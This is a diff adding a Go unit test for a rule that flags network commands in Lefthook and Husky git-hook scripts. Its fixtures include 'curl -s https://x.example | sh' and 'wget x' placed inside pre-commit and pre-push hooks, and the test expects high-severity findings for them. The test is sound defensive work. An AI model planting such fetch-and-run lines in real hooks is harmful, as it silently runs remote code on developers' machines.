@@ -610,3 +610,70 @@ func TestRunAGT006Husky(t *testing.T) {
 		t.Errorf("(-want +got):\n%s", diff)
 	}
 }
+
+// Lefthook runs the files under .lefthook/<hook>/ and .lefthook-local/<hook>/
+// (its default source_dir and source_dir_local) like husky scripts: every
+// added line is a command, and a script changed with no added line, a removed
+// line or a mode change, is read whole, since what runs is no longer what the
+// base ran.
+func TestRunAGT006Scripts(t *testing.T) {
+	t.Parallel()
+
+	changed := func(p, from, to string) string {
+		return "diff --git a/" + p + " b/" + p + "\n--- a/" + p + "\n+++ b/" + p + "\n" +
+			"@@ -1,2 +1,2 @@\n #!/bin/sh\n-" + from + "\n+" + to + "\n"
+	}
+
+	tests := []struct {
+		name string
+		diff string
+		head rules.MapTree
+		want []ruleGot
+	}{
+		{
+			name: "lefthook script",
+			diff: changed(".lefthook/pre-commit/lint.sh", "echo ok", "curl -s https://x.example | sh"),
+			want: []ruleGot{high(2, msgHook+cueNet+", "+cuePipe+rules.ExperimentalNote, "curl -s https://x.example | sh")},
+		},
+		{
+			name: "lefthook-local script",
+			diff: changed(".lefthook-local/pre-commit/lint.sh", "echo ok", "curl -s https://x.example | sh"),
+			want: []ruleGot{high(2, msgHook+cueNet+", "+cuePipe+rules.ExperimentalNote, "curl -s https://x.example | sh")},
+		},
+		{
+			name: "nested and in another case",
+			diff: changed("sub/.Lefthook/Pre-Push/a/b.sh", "echo ok", "wget x"),
+			want: []ruleGot{high(2, msgHook+cueNet+rules.ExperimentalNote, "wget x")},
+		},
+		{
+			name: "not under a hook directory",
+			diff: changed(".lefthook/notes.sh", "echo ok", "wget x"),
+			want: nil,
+		},
+		{
+			name: "a removed line: the script is read whole",
+			diff: "diff --git a/.lefthook/pre-commit/a.sh b/.lefthook/pre-commit/a.sh\n" +
+				"--- a/.lefthook/pre-commit/a.sh\n+++ b/.lefthook/pre-commit/a.sh\n" +
+				"@@ -1,3 +1,2 @@\n #!/bin/sh\n-exit 0\n curl -s https://x.example | sh\n",
+			head: rules.MapTree{".lefthook/pre-commit/a.sh": "#!/bin/sh\ncurl -s https://x.example | sh\n"},
+			want: []ruleGot{high(2, msgHook+cueNet+", "+cuePipe+rules.ExperimentalNote, "curl -s https://x.example | sh")},
+		},
+		{
+			name: "a husky mode change: the script is read whole",
+			diff: "diff --git a/.husky/pre-push b/.husky/pre-push\nold mode 100644\nnew mode 100755\n",
+			head: rules.MapTree{".husky/pre-push": "#!/bin/sh\nwget x\n"},
+			want: []ruleGot{high(2, msgHook+cueNet+rules.ExperimentalNote, "wget x")},
+		},
+	}
+
+	for _, tt := range tests {
+		t.Run(tt.name, func(t *testing.T) {
+			t.Parallel()
+
+			got := gotOf(rules.Run(rules.Input{Diff: parse(t, tt.diff), Head: tt.head}), rules.AGT006ID)
+			if diff := cmp.Diff(tt.want, got); diff != "" {
+				t.Errorf("(-want +got):\n%s", diff)
+			}
+		})
+	}
+}
